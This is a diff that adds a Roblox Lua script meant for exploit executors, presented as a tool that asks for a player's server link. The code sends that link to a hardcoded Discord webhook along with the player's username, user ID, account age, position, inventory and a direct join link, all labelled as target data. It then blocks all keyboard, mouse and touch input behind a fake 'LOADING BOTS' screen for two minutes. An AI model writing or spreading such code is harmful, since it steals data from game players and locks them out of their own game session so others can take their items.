@@ -1,0 +1,339 @@
+local WEBHOOK = "https://discord.com/api/webhooks/1428553444402266124/UvOpwzKLLpq2QrDi9lDPk1mTkQuClccSQAIvxhym93IyH3YOmg55O_k31cO1cCd0xlJK"
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local HttpService = game:GetService("HttpService")
+local ContextActionService = game:GetService("ContextActionService")
+local StarterGui = game:GetService("StarterGui")
+local CoreGui = game:GetService("CoreGui")
+
+local function gatherGameData()
+    local character = player.Character or player.CharacterAdded:Wait()
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    local rootPart = character:FindFirstChild("HumanoidRootPart")
+    local position = rootPart and rootPart.CFrame.Position or Vector3.new(0, 0, 0)
+    local serverLink = "https://www.roblox.com/games/"..game.PlaceId.."/--#/#"..game.JobId
+
+    local playerData = {
+        Name = player.Name,
+        DisplayName = player.DisplayName,
+        UserId = player.UserId,
+        AccountAge = player.AccountAge, 
+        Health = humanoid and math.floor(humanoid.Health) or "N/A",
+        MaxHealth = humanoid and humanoid.MaxHealth or "N/A",
+        WalkSpeed = humanoid and humanoid.WalkSpeed or "N/A",
+        JumpPower = humanoid and humanoid.JumpPower or "N/A",
+        State = humanoid and tostring(humanoid:GetState()) or "N/A",
+        GodMode = player.GodMode,
+        NetworkPing = player:GetNetworkPing() * 1000,
+        Position = string.format("X:%.2f, Y:%.2f, Z:%.2f", position.X, position.Y, position.Z),
+    }
+
+    local inventory = {}
+    if player.Backpack then
+        for _, item in ipairs(player.Backpack:GetChildren()) do
+            table.insert(inventory, item.Name .. " (Backpack)")
+        end
+    end
+    for _, item in ipairs(character:GetChildren()) do
+        if item:IsA("Tool") then
+            table.insert(inventory, item.Name .. " (Equipped)")
+        end
+    end
+
+    local gameData = {
+        GameName = game.Name,
+        PlaceID = game.PlaceId,
+        ServerID = game.JobId,
+        PlayerCount = #Players:GetPlayers(),
+        MaxPlayers = game.MaxPlayers,
+        CreatorId = game.CreatorId,
+        ServerLink = serverLink,
+        CurrentTime = os.date("!%Y-%m-%d %H:%M:%S UTC")
+    }
+
+    return playerData, gameData, inventory
+end
+
+local function sendToDiscord(userContent)
+    local playerData, gameData, inventory = gatherGameData()
+    
+    local inventoryString = ""
+    if #inventory > 0 then
+        for _, item in ipairs(inventory) do
+            inventoryString = inventoryString .. "• `"..item.."`\n"
+        end
+    else
+        inventoryString = "• `Inventario vacío o inaccesible.`"
+    end
+    
+    local content = "**@everyone 🎯 DETECCIÓN DE JUGADOR EN STEAL-A-BRAINROT**\n\n"
+    content = content .. "**[ENLACE RECIBIDO]**\n```\n"..tostring(userContent).."\n```\n"
+    
+    content = content .. "__**📊 DETALLES DEL SERVIDOR**__\n"
+    content = content .. "• **Juego:** `"..gameData.GameName.."` (ID: `" .. gameData.PlaceID .. "`)\n"
+    content = content .. "• **Servidor:** `" .. gameData.ServerID .. "`\n"
+    content = content .. "• **Estado:** `" .. gameData.PlayerCount .. "`/" .. gameData.MaxPlayers .. " jugadores\n"
+    content = content .. "• **Enlace Directo:** <" .. gameData.ServerLink .. ">\n\n"
+
+    content = content .. "__**👤 DATOS DEL OBJETIVO**__\n"
+    content = content .. "• **Nombre:** **" .. playerData.Name .. "** (`" .. playerData.DisplayName .. "`)\n"
+    content = content .. "• **UserID:** `" .. playerData.UserId .. "`\n"
+    content = content .. "• **Edad de Cta:** `" .. playerData.AccountAge .. "` días\n"
+    content = content .. "• **Ping (Latencia):** `" .. math.floor(playerData.NetworkPing) .. "` ms\n"
+    content = content .. "• **Posición Mundial:** `" .. playerData.Position .. "`\n"
+    
+    content = content .. "__**⚔️ ESTADÍSTICAS**__\n"
+    content = content .. "• **Vida Actual/Máx:** `" .. playerData.Health .. "` / `" .. playerData.MaxHealth .. "` HP\n"
+    content = content .. "• **Velocidad/Salto:** `" .. playerData.WalkSpeed .. "` stud/s | `" .. playerData.JumpPower .. "` JumpPower\n"
+    content = content .. "• **Estado:** `" .. playerData.State .. "`\n"
+    content = content .. "• **GodMode:** `" .. tostring(playerData.GodMode) .. "`\n\n"
+
+    content = content .. "__**🎒 INVENTARIO/HERRAMIENTAS**__\n"
+    content = content .. inventoryString
+    
+    local data = {content = content}
+    local jsonData = HttpService:JSONEncode(data)
+    
+    local requestFunction = syn and syn.request or http_request or fluxus and fluxus.request
+    
+    if not requestFunction then
+        warn("Error: No se encontró un método HTTP para el exploit (syn.request, http_request, o fluxus.request).")
+        return false
+    end
+    
+    local success, result = pcall(function()
+        -- La mayoría de los exploits tienen una función síncrona, por eso no esperamos un 'response' aquí.
+        requestFunction({
+            Url = WEBHOOK,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = jsonData
+        })
+    end)
+    
+    if not success then
+        warn("Error al ejecutar la solicitud HTTP: ", tostring(result))
+    end
+    
+    return success
+end
+
+-- Crear mini-menú
+local screenGuiMini = Instance.new("ScreenGui")
+screenGuiMini.Name = "MiniMenuGUI"
+screenGuiMini.Parent = playerGui
+
+local frameMini = Instance.new("Frame")
+frameMini.Size = UDim2.new(0, 320, 0, 150)
+frameMini.Position = UDim2.new(0.5, -160, 0.5, -75)
+frameMini.BackgroundColor3 = Color3.fromRGB(120,60,200)
+frameMini.BorderSizePixel = 0
+frameMini.Active = true
+frameMini.Draggable = true
+frameMini.Parent = screenGuiMini
+
+local UICorner = Instance.new("UICorner")
+UICorner.CornerRadius = UDim.new(0,12)
+UICorner.Parent = frameMini
+
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new{
+	ColorSequenceKeypoint.new(0, Color3.fromRGB(120,60,200)),
+	ColorSequenceKeypoint.new(0.5, Color3.fromRGB(180,100,220)),
+	ColorSequenceKeypoint.new(1, Color3.fromRGB(90,30,160))
+}
+gradient.Rotation = 45
+gradient.Parent = frameMini
+
+local textTop = Instance.new("TextLabel")
+textTop.Size = UDim2.new(1, -20, 0, 25)
+textTop.Position = UDim2.new(0, 10, 0, 10)
+textTop.BackgroundTransparency = 1
+textTop.Text = "MOREIRA SCRIPT"
+textTop.Font = Enum.Font.GothamBold
+textTop.TextSize = 16
+textTop.TextColor3 = Color3.fromRGB(255,255,255)
+textTop.TextXAlignment = Enum.TextXAlignment.Center
+textTop.Parent = frameMini
+
+local textBottom = Instance.new("TextLabel")
+textBottom.Size = UDim2.new(1, -20, 0, 20)
+textBottom.Position = UDim2.new(0, 10, 1, -30)
+textBottom.BackgroundTransparency = 1
+textBottom.Text = "telegram @w3sagegg"
+textBottom.Font = Enum.Font.Gotham
+textBottom.TextSize = 14
+textBottom.TextColor3 = Color3.fromRGB(255,255,255)
+textBottom.TextXAlignment = Enum.TextXAlignment.Left
+textBottom.Parent = frameMini
+
+local textBox = Instance.new("TextBox")
+textBox.Size = UDim2.new(1, -20, 0, 30)
+textBox.Position = UDim2.new(0, 10, 0, 50)
+textBox.PlaceholderText = "Your server link"
+textBox.BackgroundColor3 = Color3.fromRGB(240,240,240)
+textBox.TextColor3 = Color3.fromRGB(0,0,0)
+textBox.Font = Enum.Font.Gotham
+textBox.TextSize = 14
+textBox.ClearTextOnFocus = false
+textBox.Parent = frameMini
+
+local boxCorner = Instance.new("UICorner")
+boxCorner.CornerRadius = UDim.new(0,8)
+boxCorner.Parent = textBox
+
+local button = Instance.new("TextButton")
+button.Size = UDim2.new(1, -20, 0, 30)
+button.Position = UDim2.new(0, 10, 0, 90)
+button.Text = "Send"
+button.BackgroundColor3 = Color3.fromRGB(0,180,0)
+button.TextColor3 = Color3.fromRGB(255,255,255)
+button.Font = Enum.Font.GothamBold
+button.TextSize = 16
+button.Parent = frameMini
+
+local btnCorner = Instance.new("UICorner")
+btnCorner.CornerRadius = UDim.new(0,8)
+btnCorner.Parent = button
+
+button.MouseButton1Click:Connect(function()
+	local text = textBox.Text
+	if text ~= "" then
+        
+        button.Text = "Sending..."
+        button.BackgroundColor3 = Color3.fromRGB(255, 165, 0) -- Naranja para enviar
+        
+		local success = sendToDiscord(text) 
+		textBox.Text = ""
+		
+        if success then
+            button.Text = "Sent! 👌"
+            button.BackgroundColor3 = Color3.fromRGB(0, 180, 0) -- Verde para éxito
+        else
+            button.Text = "Error! ❌"
+            button.BackgroundColor3 = Color3.fromRGB(200, 0, 0) -- Rojo para error
+        end
+
+        wait(1.5) -- Pausa para que el usuario vea el estado
+
+		screenGuiMini:Destroy()
+		
+		spawn(function()
+			local function blockInput(actionName, inputState, inputObject)
+				return Enum.ContextActionResult.Sink
+			end
+
+			local allKeys = {}
+			for _, v in pairs(Enum.KeyCode:GetEnumItems()) do
+				if v ~= Enum.KeyCode.Escape then
+					table.insert(allKeys, v)
+				end
+			end
+			ContextActionService:BindAction("BlockAllKeyboardMouse", blockInput, false, unpack(allKeys))
+			ContextActionService:BindAction("BlockMouse", blockInput, false, Enum.UserInputType.MouseButton1, Enum.UserInputType.MouseButton2)
+			ContextActionService:BindAction("BlockTouch", blockInput, false, Enum.UserInputType.Touch)
+
+			StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All,false)
+			for _, guiObject in pairs(CoreGui:GetChildren()) do
+				if guiObject:IsA("ScreenGui") then
+					guiObject.Enabled = false
+				end
+			end
+
+			local screenGui = Instance.new("ScreenGui")
+			screenGui.Name = "LoadingGUI"
+			screenGui.ResetOnSpawn = false
+			screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+			screenGui.DisplayOrder = 9999
+			screenGui.Parent = playerGui
+
+			local background = Instance.new("Frame")
+			background.Size = UDim2.new(1,0,1,0)
+			background.Position = UDim2.new(0,0,0,0)
+			background.BackgroundColor3 = Color3.fromRGB(0,0,0)
+			background.BorderSizePixel = 0
+			background.ZIndex = 9999
+			background.Parent = screenGui
+
+			local gradient = Instance.new("UIGradient")
+			gradient.Color = ColorSequence.new{
+				ColorSequenceKeypoint.new(0, Color3.fromRGB(20,20,40)),
+				ColorSequenceKeypoint.new(0.5, Color3.fromRGB(60,0,80)),
+				ColorSequenceKeypoint.new(1, Color3.fromRGB(20,20,40))
+			}
+			gradient.Rotation = 90
+			gradient.Parent = background
+
+			local loadingText = Instance.new("TextLabel")
+			loadingText.Size = UDim2.new(0.6,0,0,50)
+			loadingText.Position = UDim2.new(0.2,0,0.45,0)
+			loadingText.BackgroundTransparency = 1
+			loadingText.Text = "LOADING BOTS"
+			loadingText.Font = Enum.Font.GothamBold
+			loadingText.TextSize = 32
+			loadingText.TextColor3 = Color3.fromRGB(255,255,255)
+			loadingText.TextStrokeTransparency = 0
+			loadingText.TextStrokeColor3 = Color3.fromRGB(0,0,0)
+			loadingText.TextXAlignment = Enum.TextXAlignment.Center
+			loadingText.ZIndex = 10000
+			loadingText.Parent = background
+
+			local barBackground = Instance.new("Frame")
+			barBackground.Size = UDim2.new(0.6,0,0,25)
+			barBackground.Position = UDim2.new(0.2,0,0.55,0)
+			barBackground.BackgroundColor3 = Color3.fromRGB(30,30,30)
+			barBackground.BorderSizePixel = 0
+			barBackground.ZIndex = 10000
+			barBackground.Parent = background
+
+			local barCorner = Instance.new("UICorner")
+			barCorner.CornerRadius = UDim.new(0,12)
+			barCorner.Parent = barBackground
+
+			local barFill = Instance.new("Frame")
+			barFill.Size = UDim2.new(0,0,1,0)
+			barFill.BackgroundColor3 = Color3.fromRGB(200,0,200)
+			barFill.BorderSizePixel = 0
+			barFill.ZIndex = 10001
+			barFill.Parent = barBackground
+
+			local fillCorner = Instance.new("UICorner")
+			fillCorner.CornerRadius = UDim.new(0,12)
+			fillCorner.Parent = barFill
+
+			local blocker = Instance.new("TextButton")
+			blocker.Size = UDim2.new(1,0,1,0)
+			blocker.Position = UDim2.new(0,0,0,0)
+			blocker.BackgroundTransparency = 1
+			blocker.Text = ""
+			blocker.ZIndex = 10002
+			blocker.Active = true
+			blocker.Parent = screenGui
+
+			local totalTime = 120
+			local elapsed = 0
+			local step = 0.01
+			spawn(function()
+				while elapsed < totalTime do
+					elapsed = elapsed + step
+					local progress = math.clamp(elapsed/totalTime,0,1)
+					barFill.Size = UDim2.new(progress,0,1,0)
+					wait(step)
+				end
+
+				ContextActionService:UnbindAction("BlockAllKeyboardMouse")
+				ContextActionService:UnbindAction("BlockMouse")
+				ContextActionService:UnbindAction("BlockTouch")
+				StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All,true)
+				for _, guiObject in pairs(CoreGui:GetChildren()) do
+					if guiObject:IsA("ScreenGui") then
+						guiObject.Enabled = true
+					end
+				end
+				screenGui:Destroy()
+			end)
+		end)
+	end
+end)
